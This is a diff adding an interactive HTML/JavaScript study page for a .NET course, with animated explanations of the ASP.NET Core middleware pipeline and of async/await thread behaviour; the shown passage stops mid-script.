+  .bbody b{color:var(--txt)}
+  .kv{display:grid;grid-template-columns:118px 1fr;gap:6px 10px;font-size:12.8px;line-height:1.55;margin:10px 0 0}
+  .kv dt{color:var(--dim);font:600 9.5px ui-monospace,monospace;letter-spacing:.07em;text-transform:uppercase;padding-top:3px}
+  .kv dd{margin:0;color:var(--mut);min-width:0}
+  .kv dd b{color:var(--txt)}
+  .presets{display:flex;gap:6px;flex-wrap:wrap;margin:6px 0 0}
+  .presets button{font-size:11.5px;min-height:30px;padding:5px 9px;font-family:ui-monospace,monospace}
+
+  /* gates */
+  .gates{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px}
+  .gate{border:1px solid var(--line);border-radius:12px;background:var(--panel);padding:12px 14px;box-shadow:var(--shadow)}
+  .ghead{display:flex;gap:8px;align-items:baseline;flex-wrap:wrap;margin-bottom:5px}
+  .gnum{font:700 11px ui-monospace,monospace;color:var(--acc)}
+  .gname{font-size:13px;font-weight:600;color:var(--txt)}
+  .gmarks{margin-left:auto;font:600 10.5px ui-monospace,monospace;color:var(--dim);white-space:nowrap}
+  .ghook{font-size:12.5px;line-height:1.55;color:var(--mut);margin:3px 0 8px}
+  .ghook b{color:var(--dim);font-weight:600}
+  .gq{font-size:13.2px;line-height:1.55;color:var(--txt);margin:0 0 6px;font-weight:600}
+  .ga{display:none;margin-top:9px;border-top:1px dashed var(--line);padding-top:9px;font-size:12.8px;line-height:1.6;color:var(--mut)}
+  .gate.open .ga{display:block}
+  .ga b{color:var(--txt)}
+  .ga p{margin:0 0 7px}
+  .ga p:last-child{margin-bottom:0}
+
+  @media (max-width:820px){
+    .mythbox{grid-template-columns:1fr}
+    .mythbox .myth{border-right:0;border-bottom:1px solid var(--line)}
+    .tracegrid{grid-template-columns:1fr}
+    .bindgrid{grid-template-columns:1fr}
+    .tracks{grid-template-columns:1fr}
+    .gates{grid-template-columns:1fr}
+    .stat4{grid-template-columns:repeat(2,minmax(0,1fr))}
+    .brow{grid-template-columns:96px 1fr;gap:4px 8px}
+    .brow .bst{grid-column:1 / -1;text-align:left}
+  }
+  @media (max-width:780px){
+    .olayer{grid-template-columns:1fr;gap:5px}
+    .odir{display:none}
+    .oin em,.oout em{display:inline;margin:0 5px 0 0}
+  }
+  @media (max-width:640px){
+    .kv{grid-template-columns:1fr;gap:1px 0}
+    .kv dd{margin-bottom:7px}
+    .iogrid{grid-template-columns:repeat(12,minmax(0,1fr))}
+    .alane{grid-template-columns:34px 1fr}
+    .tracks{gap:6px}
+    .bindgrid > div{min-width:0}
+    .presets button{font-size:11px}
+    .ncount{font-size:19px}
+  }
+  @media print{
+    .hookbox,.mythbox{border:1px solid #999}
+  }
+
+  .ulist{margin:8px 0 0;padding-left:20px}
+  .ulist li{font-size:12.8px;line-height:1.6;color:var(--mut);margin:4px 0}
+  .ulist li b{color:var(--txt)}
+
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header class="top">
+    <div>
+      <p class="eyebrow">CSC378 · .NET Centric Computing · deep dives</p>
+      <h1>See the mechanism, <span>earn the marks</span></h1>
+    </div>
+    <div class="acts">
+      <a class="ghost" href="ncc-cram.html">24 answers</a>
+      <a class="ghost" href="ncc-visual.html">10 visuals</a>
+      <a class="ghost" href="index.html">Center</a>
+      <button id="theme" aria-label="Toggle light and dark mode" title="Toggle light / dark">
+        <svg class="ico i-moon" viewBox="0 0 24 24"><path d="M21 12.8A9 9 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8Z"/></svg>
+        <svg class="ico i-sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.5v2M12 19.5v2M4.2 4.2l1.4 1.4M18.4 18.4l1.4 1.4M2.5 12h2M19.5 12h2M4.2 19.8l1.4-1.4M18.4 5.6l1.4-1.4"/></svg>
+      </button>
+    </div>
+  </header>
+
+  <p class="lede">Eight mechanisms examiners love to catch people on. Each one starts with <b>the surprising bit</b>, lets you poke it, kills a myth, and ends with the exact lines to write. Finish with <b>the 9 unit gates</b> — the one question each unit is really asking. If you can explain the hook out loud, the marks follow.</p>
+
+  <div class="tabs" id="tabs"></div>
+  <div id="stage"></div>
+
+  <footer>
+    <span><a href="ncc-cram.html">24 answers</a> · <a href="ncc-visual.html">10 visuals</a> · <a href="index.html">Center</a></span>
+    <span>Works offline · light / dark · print-ready</span>
+  </footer>
+</div>
+
+<script src="data/sure.js"></script>
+<script>
+(function () {
+"use strict";
+
+var stage = document.getElementById("stage");
+var tabsEl = document.getElementById("tabs");
+var timers = [];
+function clearT() { timers.forEach(function (t) { clearTimeout(t); clearInterval(t); }); timers = []; }
+function later(fn, ms) { var id = setTimeout(fn, ms); timers.push(id); return id; }
+function every(fn, ms) { var id = setInterval(fn, ms); timers.push(id); return id; }
+function esc(s) {
+  return String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;");
+}
+function enc(s) { return encodeURIComponent(String(s == null ? "" : s)).replace(/%20/g, "+"); }
+function press(root, attr, val) {
+  Array.prototype.forEach.call(root.querySelectorAll("[" + attr + "]"), function (b) {
+    b.setAttribute("aria-pressed", String(b.getAttribute(attr) === String(val)));
+  });
+}
+function stepper(ctl, opts) {
+  ctl.innerHTML = '<button class="ghost" data-st="prev">← Prev</button>' +
+    '<button class="go" data-st="next">Next →</button>' +
+    '<button class="ghost" data-st="auto">Auto ▶</button>' +
+    '<span class="vstep" data-st="lab"></span>';
+  var auto = null;
+  var lab = ctl.querySelector('[data-st="lab"]');
+  var autoBtn = ctl.querySelector('[data-st="auto"]');
+  function upd() { lab.textContent = opts.label(opts.getIndex()); }
+  function stopAuto() { if (auto) { clearInterval(auto); auto = null; autoBtn.textContent = "Auto ▶"; } }
+  ctl.querySelector('[data-st="prev"]').addEventListener("click", function () {
+    stopAuto(); opts.setIndex(Math.max(0, opts.getIndex() - 1)); opts.draw(); upd();
+  });
+  ctl.querySelector('[data-st="next"]').addEventListener("click", function () {
+    stopAuto(); opts.setIndex(Math.min(opts.getCount() - 1, opts.getIndex() + 1)); opts.draw(); upd();
+  });
+  autoBtn.addEventListener("click", function () {
+    if (auto) { stopAuto(); return; }
+    if (opts.getIndex() >= opts.getCount() - 1) { opts.setIndex(0); opts.draw(); upd(); }
+    autoBtn.textContent = "Pause ❚❚";
+    auto = setInterval(function () {
+      if (opts.getIndex() >= opts.getCount() - 1) { stopAuto(); return; }
+      opts.setIndex(opts.getIndex() + 1); opts.draw(); upd();
+    }, opts.autoMs || 1250);
+    timers.push(auto);
+  });
+  return { refresh: upd, stop: stopAuto };
+}
+
+/* =========================================================
+   bank cross-references
+   ========================================================= */
+var CRAM = {};
+["ncc-13","ncc-1","ncc-27","ncc-41","ncc-15","ncc-5","ncc-18","ncc-71","ncc-14","ncc-28","ncc-19","ncc-66","ncc-3","ncc-29","ncc-32","ncc-21","ncc-8","ncc-23","ncc-58","ncc-45","ncc-24","ncc-11","ncc-25","ncc-70"]
+  .forEach(function (id) { CRAM[id] = 1; });
+var QTOPIC = {
+  "ncc-1": "lambda + async file read",
+  "ncc-3": "need for ORM + ADO.NET + fetch",
+  "ncc-5": ".NET architecture & design",
+  "ncc-9": "XSS output encoding",
+  "ncc-10": "partial class + session state",
+  "ncc-15": ".NET / Core / Mono + compile flow",
+  "ncc-17": "async/await pattern",
+  "ncc-18": "ASP.NET Core architecture",
+  "ncc-19": "model binding + validation",
+  "ncc-20": "Connection/Command/Reader/Adapter",
+  "ncc-21": "TempData vs Session vs ViewData",
+  "ncc-22": "Cache strategy",
+  "ncc-29": "EF advantages + INSERT/SELECT",
+  "ncc-31": "MVC patterns-based sites",
+  "ncc-32": "state management, client side",
+  "ncc-35": "DI container lifecycle",
+  "ncc-37": "ORM + open redirect",
+  "ncc-44": "DataAdapter + URL routing",
+  "ncc-45": "SQLi scenario",
+  "ncc-47": "IoC services & registration",
+  "ncc-58": "cookies + XSS case",
+  "ncc-65": "HTTP + MVC pattern",
+  "ncc-66": "DI & IoC container",
+  "ncc-70": "build/run/deploy + SQLi",
+  "ncc-71": "stateless HTTP + EF insert",
+  "ncc-72": "open redirect + Docker",
+  "ncc-76": "data model/context + routing",
+  "ncc-77": "manage session state",
+  "ncc-78": "prevent SQL injection"
+};
+function refsHtml(ids) {
+  return '<div class="refs"><b>Appears in the question bank</b>' + ids.map(function (id) {
+    var t = QTOPIC[id] || "";
+    if (CRAM[id]) return '<a class="refchip" href="ncc-cram.html#' + id + '" title="Answer in NCC 24">' + id + ' · ' + esc(t) + '</a>';
+    return '<span class="refchip static" title="' + esc(t) + '">' + id + ' · ' + esc(t) + '</span>';
+  }).join("") + '</div>';
+}
+
+/* =========================================================
+   the deep dives
+   ========================================================= */
+var TOPICS = [
+
+/* ---------------- 1 · pipeline onion ---------------- */
+{
+  id: "onion", nav: "Pipeline onion", u: "U3·U4",
+  tag: "U3 · U4 · HTTP + ASP.NET Core", title: "The pipeline is an onion, not a list",
+  hook: "Middleware isn't a script that runs top-to-bottom once. Every <code>Use…</code> wraps everything registered after it: the request goes down, and the response climbs back up through the same layers in reverse.",
+  logic:
+    "<p><b>The shape of Program.cs is a chain of wrappers.</b> Each middleware receives the <code>HttpContext</code> and a <code>next</code> delegate. Calling <code>await next()</code> hands the request to the layers below; when they finish, control returns to the same middleware — and by then the response is already being built.</p>" +
+    "<p><b>Order is behaviour.</b> <code>UseRouting</code> must run before <code>UseAuthorization</code> / endpoints so the endpoint is known; <code>UseAuthentication</code> must run before <code>UseAuthorization</code> so <code>HttpContext.User</code> is filled; <code>UseStaticFiles</code> early lets CSS and images skip routing completely.</p>" +
+    "<p><b>Short-circuit:</b> middleware that never calls <code>next()</code> ends the request — a static file is served, a 401 challenge is sent, a redirect is returned. <b>Exception:</b> an exception unwinds the whole stack to a <code>try/catch</code> middleware registered above the throw; the layers in between never see a response.</p>" +
+    "<p><b>Where MVC sits:</b> Routing chooses the endpoint (controller + action). The endpoint runs the action, which returns an <code>IActionResult</code>; executing that result writes the body — Razor HTML for <code>View()</code>, JSON for <code>Ok()</code>.</p>",
+  myth: { m: "Middleware runs from top to bottom, once.", t: "Each layer wraps everything after it: the request descends and the response retraces the same layers upward." },
+  marks: [
+    ["Pipeline order · 2", "Kestrel → Exception handler → HTTPS redirection → Static files → Routing → Authentication → Authorization → Endpoint (controller action)."],
+    ["Request descends · 2", "Each middleware can inspect or modify the request, short-circuit, or <code>await next()</code> to pass it deeper."],
+    ["Response ascends · 1", "After <code>await next()</code> the response returns through the same middleware in reverse — headers, logging, error handling happen there."],
+    ["MVC's place · 2", "Routing picks the controller action; the endpoint runs it and executes the <code>IActionResult</code> (View → HTML, Ok → JSON, NotFound → 404)."],
+    ["Short-circuit & exception · 2", "Static file or auth challenge never reaches the controller; an exception unwinds to the Exception handler registered above it."],
+    ["Example · 1", "<code>/css/site.css</code> is answered by Static files; <code>/Admin/Users</code> anonymous is challenged by Authorization; <code>/Products/5</code> runs the full pipeline."]
+  ],
+  refs: ["ncc-18", "ncc-31", "ncc-65"],
+  build: function (body) {
+    var LAYERS = [
+      { n: "Exception handler", in: "try { await next(); } catch { log the error, then write 500 or redirect to /Home/Error }", out: "normal responses pass straight back; adds nothing unless it caught an error" },
+      { n: "HTTPS redirection", in: "if the request arrived over http:// → 307 to https:// and stop (next is not called)", out: "passes the response back; adds HSTS in production" },
+      { n: "Static files", in: "if the path matches a file in wwwroot → write the file and return (next is never called)", out: "sends the file with Content-Type; only reached if the file existed" },
+      { n: "Routing", in: "matches the URL to an endpoint → stores it on HttpContext.GetEndpoint()", out: "endpoint chosen: ProductsController.Detail(5)" },
+      { n: "Authentication", in: "reads the auth cookie / token → sets HttpContext.User (anonymous if none)", out: "may refresh the auth cookie" },
+      { n: "Authorization", in: "checks [Authorize] / policies against HttpContext.User → 401/403 or a 302 to login", out: "allowed → passes the request down; nothing to add on the way out" },
+      { n: "Endpoint (MVC)", in: "runs the action (model binding + DI scope) and gets an IActionResult", out: "executes the result: View → HTML, Ok → JSON, NotFound → 404" }
+    ];
+    var SCEN = {
+      css:    { label: "GET /css/site.css", stop: 2, code: "200 · text/css", resp: "Static files wrote the file (200 text/css) and returned without calling next()", note: "Static files found the file and answered it — routing, auth and the controller never run. No exception, just no next()." },
+      denied: { label: "GET /Admin/Users · anonymous", stop: 5, code: "302 → /Account/Login", resp: "Authorization challenged (302 → /Account/Login) and returned — the controller never ran", note: "Authorization checks [Authorize] against HttpContext.User and challenges here. The controller is never reached." },
+      ok:     { label: "GET /Products/5 · signed in", stop: 6, code: "200 · text/html", resp: "Endpoint (MVC) wrote View → HTML (200)", note: "All seven layers ran. The action returned View(model); the response climbs back up through every layer in reverse." },
+      boom:   { label: "GET /Orders · action throws", stop: 6, code: "500 · caught at layer 1", ex: true, resp: "", note: "The exception unwinds the stack straight to the Exception handler. Layers 2–7 never see the error, and the 500 leaves from layer 1." }
+    };
+    var cur = "ok", bug = false, phasesList = [], k = -1;
+
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="vctl seg" id="oscen">' +
+          Object.keys(SCEN).map(function (key) { return '<button class="ghost" data-sc="' + key + '">' + esc(SCEN[key].label) + '</button>'; }).join("") +
+        '</div>' +
+        '<div class="vctl" style="margin-bottom:10px">' +
+          '<button class="go" id="orun">Run ▶</button>' +
+          '<button class="ghost" id="obug">Try the order bug: swap AuthN ↔ AuthZ</button>' +
+          '<span class="vstep" id="ostep"></span>' +
+        '</div>' +
+        '<div class="ostatus" id="ostat"></div>' +
+        '<div class="onion" id="oonion"></div>' +
+        '<p class="vnote"><b>Registration order = request order.</b> Each <code>Use…</code> wraps everything registered after it. <code>app.Run</code> is the terminal middleware — it never calls next. Above order is the standard MVC template.</p>' +
+      '</div>' +
+      '<div class="vcard"><h3 class="vh3">Trace</h3><div class="log" id="olog">Pick a scenario, then press Run.</div></div>';
+
+    var onion = body.querySelector("#oonion"), stat = body.querySelector("#ostat"), logEl = body.querySelector("#olog"), stepEl = body.querySelector("#ostep");
+    var scenEl = body.querySelector("#oscen"), bugBtn = body.querySelector("#obug");
+
+    function orderIds() { return bug ? [0, 1, 2, 3, 5, 4, 6] : [0, 1, 2, 3, 4, 5, 6]; }
+    function scene() {
+      var s = SCEN[cur];
+      if (!bug) return { stop: s.stop, ex: !!s.ex, code: s.code, note: s.note, resp: s.resp };
+      if (s.stop >= 5) return { stop: 5, ex: false, code: "302 challenge — order bug!", note: "Authorization ran before Authentication, so HttpContext.User is still anonymous. Even a signed-in user gets challenged — the order bug breaks auth.", resp: "Authorization challenged (302) before Authentication ran — even signed-in users are rejected" };
+      return { stop: s.stop, ex: false, code: s.code, note: s.note, resp: s.resp };
+    }
+    function buildPhases() {
+      var s = scene(), ord = orderIds(), path = [], out = [];
+      for (var i = 0; i < ord.length; i++) { path.push(ord[i]); if (ord[i] === s.stop) break; }
+      path.forEach(function (L) { out.push({ t: "in", L: L, line: "↓ " + (LAYERS[L].n) + " — " + LAYERS[L].in }); });
+      if (s.ex) {
+        out.push({ t: "throw", L: s.stop, line: "✖ action threw an exception — the stack unwinds" });
+        out.push({ t: "catch", L: 0, line: "✚ Exception handler caught it at layer 1 — it writes the 500 response itself" });
+        out.push({ t: "out", L: 0, line: "↑ Exception handler returns the 500 to the browser" });
+      } else {
+        for (var j = path.length - 1; j >= 0; j--) {
+          var L = path[j];
+          out.push({ t: "out", L: L, line: "↑ " + (j === path.length - 1 ? s.resp : LAYERS[L].n + " — " + LAYERS[L].out) });
+        }
+      }
+      return out;
+    }
+    function draw() {
+      var ord = orderIds(), states = {}, badges = {};
+      ord.forEach(function (L) { states[L] = "pending"; badges[L] = "·"; });
+      for (var i = 0; i <= k && i < phasesList.length; i++) {
+        var p = phasesList[i], last = i === k;
+        if (p.t === "in") { states[p.L] = last ? "in" : "down"; badges[p.L] = "↓"; }
+        else if (p.t === "out") { states[p.L] = last ? "out" : "back"; badges[p.L] = "↑"; }
+        else if (p.t === "throw") { states[p.L] = "err"; badges[p.L] = "✖"; }
+        else if (p.t === "catch") { states[p.L] = "catch"; badges[p.L] = "!"; }
+      }
+      onion.innerHTML = ord.map(function (L) {
+        var st = states[L], cls = "olayer";
+        if (st === "in") cls += " reached in hit";
+        else if (st === "down") cls += " reached in";
+        else if (st === "out") cls += " reached passed hit";
+        else if (st === "back") cls += " reached passed";
+        else if (st === "err" || st === "catch") cls += " reached err hit";
+        return '<div class="' + cls + '">' +
+          '<div class="ohead"><span class="ono">' + (ord.indexOf(L) + 1) + '</span><b>' + esc(LAYERS[L].n) + '</b><span class="odir">' + badges[L] + '</span></div>' +
+          '<div class="oin"><em>↓ request in</em>' + esc(LAYERS[L].in) + '</div>' +
+          '<div class="oout"><em>↑ response out</em>' + esc(LAYERS[L].out) + '</div>' +
+        '</div>';
+      }).join("");
+      if (k < 0 || !phasesList.length) {
+        stat.className = "ostatus";
+        stat.innerHTML = "Pick a request, then press <b>Run ▶</b>.";
+        logEl.textContent = "Pick a request, then press Run.";
+        stepEl.textContent = "";
+        return;
+      }
+      var curP = phasesList[k];
+      logEl.textContent = phasesList.slice(0, k + 1).map(function (x) { return x.line; }).join("\n");
+      logEl.scrollTop = logEl.scrollHeight;
+      stepEl.textContent = "Phase " + (k + 1) + " / " + phasesList.length;
+      var s = scene();
+      if (k < phasesList.length - 1) {
+        stat.className = "ostatus";
+        stat.innerHTML = "<span>▶ " + esc(curP.line) + "</span>";
+      } else {
+        var bad = !!(s.ex || (bug && SCEN[cur].stop >= 5));
+        stat.className = "ostatus " + (bad ? "bad" : "ok");
+        stat.innerHTML = "<b>" + esc(s.code) + "</b><span>" + esc(s.note) + "</span>";
+      }
+      press(scenEl, "data-sc", cur);
+    }
+    function idle() {
+      clearT(); phasesList = []; k = -1; draw();
+      press(scenEl, "data-sc", cur);
+      bugBtn.setAttribute("aria-pressed", String(bug));
+      bugBtn.textContent = bug ? "Order bug ON (Authentication after Authorization) — click to fix" : "Try the order bug: swap AuthN ↔ AuthZ";
+    }
+    function run() {
+      clearT(); phasesList = buildPhases(); k = 0; draw();
+      phasesList.forEach(function (_, i) {
+        if (i === 0) return;
+        later(function () { k = i; draw(); }, i * 460);
+      });
+    }
+    scenEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-sc]"); if (!b) return;
+      cur = b.dataset.sc; idle();
+    });
+    bugBtn.addEventListener("click", function () { bug = !bug; idle(); });
+    body.querySelector("#orun").addEventListener("click", run);
+    idle();
+  }
+},
+
+/* ---------------- 2 · async / await ---------------- */
+{
+  id: "async", nav: "async / await", u: "U1",
+  tag: "U1 · ncc-17 / ncc-1", title: "async/await: the thread is never 'busy waiting'",
+  hook: "No thread is created in the middle of an <code>await</code>. The method literally <b>returns early</b> — the compiler lifts its locals into a state-machine object — and a pool thread resumes it when the I/O completes.",
+  logic:
+    "<p><b>What happens at the first incomplete <code>await</code>:</b> the compiler-generated state machine saves the locals into fields, sets the state number, and subscribes a continuation on the awaited <code>Task</code>. Then it <b>returns</b> an unfinished <code>Task</code> to the caller. The thread is released back to the pool.</p>" +
+    "<p><b>When the I/O completes</b>, the continuation is queued to the thread pool. A thread (any thread — maybe a different one) calls the state machine's <code>MoveNext()</code>, which jumps straight after the <code>await</code>. There is no thread sitting and waiting in between.</p>" +
+    "<p><b>Why web apps care:</b> the thread pool is bounded. A blocking read keeps a thread idle for the whole I/O; returning it lets the same threads serve many more in-flight requests. That is <i>throughput</i>, not speed: async does nothing for CPU-bound work — compute still needs a thread (offload with <code>Task.Run</code> if you must).</p>" +
+    "<ul>" +
+      "<li>Never block on an async call: no <code>.Result</code>, no <code>.Wait()</code> — it ties up a thread and can deadlock.</li>" +
+      "<li><code>async void</code> only for event handlers: the caller cannot await it or catch its exceptions.</li>" +
+      "<li>Exceptions inside an async method are captured in the returned <code>Task</code> and rethrown at the <code>await</code>.</li>" +
+      "<li><code>await Task.WhenAll(a, b)</code> waits for several tasks in parallel; separate <code>await a; await b;</code> runs them one after the other.</li>" +
+    "</ul>",
+  myth: { m: "async makes a method run on a new thread, so it is faster.", t: "async frees the current thread while I/O is pending. It improves throughput for I/O-bound work; the continuation runs later on a pool thread." },
+  marks: [
+    ["Definition · 1", "<code>async</code> marks a method that may suspend; <code>await</code> pauses it until the awaited <code>Task</code> completes — without blocking the thread."],
+    ["Why web · 2", "I/O-bound work: the request thread returns to the pool during the wait, so the server handles more concurrent requests with the same threads."],
+    ["Code · 2", "<code>async Task&lt;string&gt; ReadAsync() { using var sr = new StreamReader(\"data.txt\"); return await sr.ReadToEndAsync(); }</code>"],
+    ["Under the hood · 1.5", "The compiler builds a state machine: locals become fields; <code>MoveNext()</code> resumes after the await; exceptions surface at the await."],
+    ["Rules · 0.5", "Avoid <code>.Result</code> / <code>.Wait()</code> / <code>async void</code>; batch with <code>Task.WhenAll</code>."]
+  ],
+  refs: ["ncc-17", "ncc-1"],
+  build: function (body) {
+    var CODE_ASYNC = [
+      "// You write:",
+      "async Task<string> ReadAsync() {",
+      "  using var sr = new StreamReader(\"data.txt\");",
+      "  return await sr.ReadToEndAsync();",
+      "}",
+      "",
+      "// What the compiler essentially builds (simplified):",
+      "class <ReadAsync>d__1 : IAsyncStateMachine {",
+      "  public int <>1__state;                  // 0 = start, 1 = resumed",
+      "  public AsyncTaskMethodBuilder<string> <>t__builder;",
+      "  public StreamReader <>s__1;             // local moved to a field",
+      "  public TaskAwaiter<string> <>u__1;",
+      "  public void MoveNext() {",
+      "    if (<>1__state == 0) {",
+      "      <>s__1 = new StreamReader(\"data.txt\");",
+      "      Task<string> t = <>s__1.ReadToEndAsync();",
+      "      if (!t.IsCompleted) {",
+      "        <>1__state = 1;",
+      "        <>u__1 = t.GetAwaiter();",
+      "        <>u__1.OnCompleted(ref this);     // register continuation, NOT a waiting thread",
+      "        return;                           // the method returns here",
+      "      }",
+      "    }",
+      "    // resumed here by whichever pool thread finishes the I/O",
+      "  }",
+      "}"
+    ].join("\n");
+
+    var mode = "sync", TH = 4, RQ = 24, IO = 300, c = null, peak = 0;
+
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="vctl">' +
+          '<div class="seg" id="amode">' +
+            '<button data-am="sync" aria-pressed="true">Blocking sync</button>' +
+            '<button data-am="async" aria-pressed="false">async / await</button>' +
+          '</div>' +
+          '<button class="go" id="arun" style="margin-left:auto">Run simulation ▶</button>' +
+        '</div>' +
+        '<div class="vctl" style="gap:14px;margin-bottom:10px">' +
+          '<label class="arange">Threads <input type="range" id="at" min="2" max="8" step="2" value="4" /><b id="atv">4</b></label>' +
+          '<label class="arange">Requests <input type="range" id="an" min="8" max="32" step="8" value="24" /><b id="anv">24</b></label>' +
+          '<label class="arange">I/O ms <input type="range" id="aio" min="100" max="500" step="100" value="300" /><b id="aiov">300</b></label>' +
+        '</div>' +
+        '<div class="alanes" id="alanes"></div>' +
+        '<div id="aiowrap" style="display:none"><div class="iogrid" id="aiogrid"></div><div class="vnote" style="margin-top:6px;font-size:12px">Each bar = one request I/O in flight. Height = progress; no thread is attached to any of them.</div></div>' +
+        '<div class="legend"><span><i class="lg1"></i>thread blocked / tied up</span><span><i class="lg2"></i>I/O in flight (no thread)</span><span><i class="lg3"></i>thread free</span></div>' +
+        '<div class="stat4">' +
+          '<div class="sbox"><span>Simulated time</span><b id="aclock">0 ms</b></div>' +
+          '<div class="sbox"><span>Requests done</span><b id="adone">0 / 24</b></div>' +
+          '<div class="sbox" id="ab1"><span>Threads tied up</span><b id="ablock">0</b></div>' +
+          '<div class="sbox" id="ab2"><span>Peak I/O in flight</span><b id="aiofly">0</b></div>' +
+        '</div>' +
+        '<div class="vmsg" id="amsg" style="margin-top:10px"><b>Run the simulation.</b> Compare how long the same requests take on the same threads — blocking vs async.</div>' +
+      '</div>' +
+      '<div class="vcard"><h3 class="vh3">What the compiler really builds for async / await</h3>' +
+        '<pre class="code">' + esc(CODE_ASYNC) + '</pre>' +
+        '<ul class="ulist">' +
+          '<li><b>async ≠ multithreading.</b> It is a compiler state machine plus a continuation callback. Threads are only involved when the continuation runs.</li>' +
+          '<li><b>CPU-bound work:</b> async does not help — the thread is busy computing anyway. Use <code>Task.Run</code> only to move CPU work off a UI thread or batch it.</li>' +
+          '<li><b>The whole chain must be async:</b> one blocking call (<code>.Result</code>, <code>.Wait()</code>, <code>Thread.Sleep</code>) high in the stack takes the benefit back.</li>' +
+        '</ul>' +
+      '</div>';
+
+    var lanesEl = body.querySelector("#alanes"), ioWrap = body.querySelector("#aiowrap"), ioGrid = body.querySelector("#aiogrid"), msg = body.querySelector("#amsg");
+    var amodeEl = body.querySelector("#amode");
+
+    function calc() {
+      if (mode === "sync") return { dur: Math.ceil(RQ / TH) * IO, sync: true };
+      var disp = Math.ceil(RQ / TH) * 2;
+      return { dur: disp + IO + 6, sync: false, disp: disp, io0: disp, io1: disp + IO };
+    }
+    function pct(x) { return (x / c.dur * 100).toFixed(3) + "%"; }
+    function resetMsg() {
+      msg.className = "vmsg";
+      msg.innerHTML = "<b>" + (mode === "sync" ? "Blocking sync selected." : "async / await selected.") + "</b> Press <b>Run simulation ▶</b> to watch the threads and the I/O.";
+    }
+    function drawAt(t) {
+      var done = 0, blocked = 0, inflight = 0;
+      Array.prototype.forEach.call(lanesEl.querySelectorAll("[data-r]"), function (el) {
+        var r = Number(el.dataset.r), s = Math.floor(r / TH) * IO, e = s + IO;
+        el.classList.toggle("on", t >= s);
+        el.classList.toggle("done", t >= e);
+      });
+      Array.prototype.forEach.call(lanesEl.querySelectorAll("[data-disp]"), function (el) { el.classList.toggle("on", t >= 0 && t < c.disp); });
+      Array.prototype.forEach.call(lanesEl.querySelectorAll("[data-free]"), function (el) { el.classList.toggle("on", t >= c.disp); });
+      var cp = t < 0 ? "0%" : pct(Math.min(t, c.dur));
+      Array.prototype.forEach.call(lanesEl.querySelectorAll(".acursor"), function (el) { el.style.left = cp; });
+      if (t >= 0) {
+        if (mode === "sync") {
+          for (var r = 0; r < RQ; r++) {
+            var s = Math.floor(r / TH) * IO, e = s + IO;
+            if (t >= e) done++;
+            if (t >= s && t < e) { inflight++; blocked++; }
+          }
+        } else {
+          if (t >= c.io1) done = RQ;
+          blocked = t < c.disp ? TH : 0;
+          if (t >= c.io0 && t < c.io1) inflight = RQ;
+        }
+      }
+      if (inflight > peak) peak = inflight;
+      body.querySelector("#aclock").textContent = (t < 0 ? 0 : Math.round(Math.min(t, c.dur))) + " ms";
+      body.querySelector("#adone").textContent = done + " / " + RQ;
+      body.querySelector("#ablock").textContent = String(blocked);
+      body.querySelector("#aiofly").textContent = String(peak);
+      if (mode === "async" && ioGrid) {
+        Array.prototype.forEach.call(ioGrid.querySelectorAll(".iocell"), function (cell) {
+          var pr = t < 0 ? 0 : Math.max(0, Math.min(1, (t - c.io0) / (c.io1 - c.io0)));
+          cell.querySelector("i").style.height = (pr * 100).toFixed(1) + "%";
+          cell.classList.toggle("done", pr >= 1);
+        });
+      }
+    }
+    function build() {
+      c = calc(); peak = 0;
+      var html = "";
+      for (var t = 0; t < TH; t++) {
+        html += '<div class="alane"><span class="alabel">T' + (t + 1) + '</span><div class="atrack">';
+        if (mode === "sync") {
+          for (var r = t; r < RQ; r += TH) {
+            var b = Math.floor(r / TH);
+            html += '<div class="ablk" data-r="' + r + '" style="left:' + pct(b * IO) + ';width:' + pct(IO) + '%" title="request ' + (r + 1) + ' hogs thread ' + (t + 1) + ' for ' + IO + ' ms">R' + (r + 1) + '</div>';
+          }
+        } else {
+          html += '<div class="ablk disp" data-disp="1" style="left:0;width:' + pct(c.disp) + '%">start</div>';
+          html += '<div class="ablk free" data-free="1" style="left:' + pct(c.disp) + ';width:' + pct(c.dur - c.disp) + '%">free — serves other requests</div>';
+        }
+        html += '<div class="acursor"></div></div></div>';
+      }
+      lanesEl.innerHTML = html;
+      ioWrap.style.display = mode === "sync" ? "none" : "block";
+      if (mode === "async") {
+        var io = "";
+        for (var i = 0; i < RQ; i++) io += '<div class="iocell" data-io="' + i + '"><i></i></div>';
+        ioGrid.innerHTML = io;
+      }
+      drawAt(-1);
+      resetMsg();
+    }
+    function finish() {
+      var syncDur = Math.ceil(RQ / TH) * IO;
+      var asyncDur = Math.ceil(RQ / TH) * 2 + IO + 6;
+      if (mode === "sync") {
+        msg.className = "vmsg bad";
+        msg.innerHTML = "<b>Blocking: " + syncDur + " ms.</b> " + RQ + " requests on " + TH + " threads, " + IO + " ms of I/O each → " + Math.ceil(RQ / TH) + " batches of " + TH + ". Every thread sat <b>blocked</b> on the read, so new requests queued for a free thread — and the CPU did nothing while waiting.";
+      } else {
+        msg.className = "vmsg ok";
+        msg.innerHTML = "<b>async/await: ~" + asyncDur + " ms.</b> All " + RQ + " reads started within the first " + (Math.ceil(RQ / TH) * 2) + " ms and overlap in the same " + IO + " ms of I/O. Threads were <b>free</b> almost the whole time. Same " + TH + " threads, about <b>×" + (syncDur / asyncDur).toFixed(1) + "</b> the throughput.";
+      }
+    }
+    function run() {
+      clearT();
+      build();
+      var frames = 62, step = c.dur / (frames - 2), t = 0;
+      drawAt(0);
+      var iv = every(function () {
+        t += step;
+        if (t >= c.dur) { t = c.dur; drawAt(t); clearInterval(iv); finish(); return; }
+        drawAt(t);
+      }, 42);
+    }
+    amodeEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-am]"); if (!b) return;
+      mode = b.dataset.am; press(amodeEl, "data-am", mode);
+      clearT(); build();
+    });
+    body.querySelector("#at").addEventListener("input", function () { TH = Number(this.value); body.querySelector("#atv").textContent = TH; clearT(); build(); });
+    body.querySelector("#an").addEventListener("input", function () { RQ = Number(this.value); body.querySelector("#anv").textContent = RQ; clearT(); build(); });
